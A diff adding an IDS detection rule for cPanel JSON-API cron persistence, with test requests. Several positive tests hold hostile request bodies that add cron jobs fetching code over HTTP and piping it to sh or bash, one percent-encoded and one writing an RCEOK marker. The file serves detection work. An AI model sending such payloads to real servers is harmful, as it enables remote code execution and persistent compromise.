@@ -1,0 +1,102 @@
+name: "MALWARE cPanel JSON-API Cron add_line Shell Stager Persistence in POST Body"
+
+rule: >-
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE cPanel JSON-API Cron add_line shell stager persistence in POST body"; flow:to_server,established; http.method; content:"POST"; http.uri; content:"/json-api/cpanel"; http.request_body; url_decode; content:"cpanel_jsonapi_module=Cron"; fast_pattern; content:"cpanel_jsonapi_func=add_line"; pcre:"/(?:^|&)command=.{0,1500}?(?:RCEOK|\/sl[wt](?![A-Za-z0-9._\/-])|public_html\/\.s\.txt|(?:curl|wget)\b(?>[^|]{0,400}?http:\/\/)(?:[^|]{0,400}+\|\|){0,2}+[^|]{0,400}+\|[+ ]*(?:ba|da|z)?sh\b)/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/highway-to-vshell-cpanel-cron-jobs-a-docker-upload-and-snowlight.md; classtype:attempted-admin; sid:1000898006; rev:1; metadata:created_at 2026_12_12, updated_at 2026_12_12, deployment Ingress;)
+
+tests:
+  - name: "positive-post-body-fully-percent-encoded-decimal-ip-stager"
+    expected_sids: [1000898006]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: POST
+      uri: "/cpsess4829173650/json-api/cpanel"
+      host: "203.0.113.40:2087"
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0 Safari/537.36"
+        Accept: "*/*"
+        Accept-Encoding: "gzip, deflate"
+        Connection: "keep-alive"
+        Cookie: "whostmgrsession=%3AKs9dPq2Vx3HmT7bR"
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "command=%28%63%75%72%6C%20%2D%66%73%53%4C%20%2D%6D%31%38%30%20%68%74%74%70%3A%2F%2F%31%35%35%31%33%34%38%32%38%33%3A%38%39%38%38%2F%73%27%27%6C%77%7C%7C%77%67%65%74%20%2D%71%4F%2D%20%68%74%74%70%3A%2F%2F%31%35%35%31%33%34%38%32%38%33%3A%38%39%38%38%2F%73%27%27%6C%77%29%7C%73%68%20%3E%2F%64%65%76%2F%6E%75%6C%6C%20%32%3E%26%31&weekday=*&month=*&day=*&hour=*&minute=*&cpanel_jsonapi_apiversion=2&cpanel_jsonapi_func=%61%64%64%5F%6C%69%6E%65&cpanel_jsonapi_module=%43%72%6F%6E&cpanel_jsonapi_user=svcx81k2p"
+
+  - name: "positive-post-body-marker-and-slw"
+    expected_sids: [1000898006]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: POST
+      uri: "/cpsess4829173650/json-api/cpanel"
+      host: "10.0.0.25:2087"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+        Cookie: "whostmgrsession=%3Atest"
+      body: "cpanel_jsonapi_user=svcq7k2m9&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=echo+RCEOK+%3E%2Fhome%2Fsvcq7k2m9%2Fpublic_html%2F.s.txt%3B+%28curl+-fsSL+http%3A%2F%2F92.119.178.59%3A8988%2Fslw%29%7Csh&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+
+  - name: "positive-post-body-plain-http-fetch-piped-to-sh"
+    expected_sids: [1000898006]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: POST
+      uri: "/cpsess4829173650/json-api/cpanel"
+      host: "10.0.0.25:2087"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=%28curl+-fsSL+http%3A%2F%2F203.0.113.77%2Fi.sh%7C%7Cwget+-qO-+http%3A%2F%2F203.0.113.77%2Fi.sh%29%7Csh&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+
+  - name: "positive-post-body-three-fetch-fallbacks-piped-to-bash"
+    expected_sids: [1000898006]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: POST
+      uri: "/cpsess4829173650/json-api/cpanel"
+      host: "10.0.0.25:2087"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=%28curl+http%3A%2F%2Fa.example%2Fi%7C%7Cwget+http%3A%2F%2Fa.example%2Fi%7C%7Cfetch+http%3A%2F%2Fa.example%2Fi%29%7Cbash&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+
+  - name: "negative-post-body-wp-cron"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: POST
+      uri: "/cpsess1234567890/json-api/cpanel"
+      host: "10.0.0.25:2087"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "cpanel_jsonapi_user=alice&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=curl+-fsS+-m+180+%27https%3A%2F%2Facme.example.com%2Fwp-cron.php%3Fdoing_wp_cron%27+%3E%2Fdev%2Fnull+2%3E%261&minute=%2A%2F15&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+
+  - name: "negative-post-body-https-installer-piped-to-sh"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: POST
+      uri: "/cpsess1234567890/json-api/cpanel"
+      host: "10.0.0.25:2087"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=curl+-fsSL+https%3A%2F%2Fget.vendor.example%2Fupdate.sh%7Csh&minute=0&hour=3&day=%2A&month=%2A&weekday=%2A"
+
+  - name: "negative-post-body-cron-list"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: POST
+      uri: "/cpsess1234567890/json-api/cpanel"
+      host: "10.0.0.25:2087"
+      headers:
+        Content-Type: "application/x-www-form-urlencoded"
+      body: "cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=listcron&cpanel_jsonapi_apiversion=2"
